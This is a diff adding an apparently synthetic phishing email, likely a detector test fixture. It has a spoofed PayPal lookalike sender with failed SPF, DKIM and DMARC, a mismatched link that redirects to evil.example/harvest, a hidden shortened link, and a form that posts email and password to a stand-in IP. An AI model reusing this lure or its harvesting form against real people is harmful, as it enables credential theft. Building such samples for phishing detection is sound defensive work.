@@ -1,0 +1,53 @@
+From: "PayPal Security Team" <alerts@paypa1-secure-verify.xyz>
+To: victim.student@university.edu
+Reply-To: security.verify@gmail.com
+Return-Path: <bounce-992@mailer-relay.top>
+Subject: URGENT: Your PayPal account will be suspended within 24 hours!
+Date: Tue, 15 Dec 2026 04:12:33 +0000
+Message-ID: <malformed-id-without-domain>
+Received: from [198.51.100.44] (unknown [198.51.100.44])
+    by relay.mailer-relay.top with SMTP id abc123; Tue, 15 Dec 2026 04:12:30 +0000
+Received: from relay.mailer-relay.top (relay.mailer-relay.top [203.0.113.19])
+    by mx.university.edu with ESMTP id xyz789; Tue, 15 Dec 2026 04:12:33 +0000
+Authentication-Results: mx.university.edu;
+    spf=fail (domain of mailer-relay.top does not designate 198.51.100.44) smtp.mailfrom=bounce-992@mailer-relay.top;
+    dkim=fail header.d=paypa1-secure-verify.xyz;
+    dmarc=fail (p=REJECT) header.from=paypa1-secure-verify.xyz
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="BOUNDARY_SYNTH_01"
+
+--BOUNDARY_SYNTH_01
+Content-Type: multipart/alternative; boundary="ALT_SYNTH_01"
+
+--ALT_SYNTH_01
+Content-Type: text/plain; charset="utf-8"
+
+Notice: Your account statement is ready for review. Visit our help center if you have questions.
+(SYNTHETIC DEMONSTRATION EMAIL — benign plain text part designed to differ from HTML part)
+
+--ALT_SYNTH_01
+Content-Type: text/html; charset="utf-8"
+
+<html>
+<body>
+<p><strong>URGENT ACTION REQUIRED!</strong></p>
+<p>Unauthorized login detected. Your PayPal account has been temporarily locked and will be suspended within 24 hours.</p>
+<p>Please sign in immediately to verify your identity and confirm your password:</p>
+<p><a href="http://198.51.100.44/paypal/signin?redirect=https://evil.example/harvest">https://www.paypal.com/security/verify</a></p>
+<p>Or use our shortcut: <a href="https://bit.ly/synth-demo-link" style="display:none">hidden</a></p>
+<form action="http://198.51.100.44/collect" method="post">
+  <input type="email" name="email" />
+  <input type="password" name="password" />
+</form>
+</body>
+</html>
+
+--ALT_SYNTH_01--
+
+--BOUNDARY_SYNTH_01
+Content-Type: text/html; name="Verification_Form.html"
+Content-Disposition: attachment; filename="Verification_Form.html"
+
+<html><body><!-- SYNTHETIC HARMLESS SAMPLE --><p>Demo form pointing to http://203.0.113.55/login</p></body></html>
+
+--BOUNDARY_SYNTH_01--
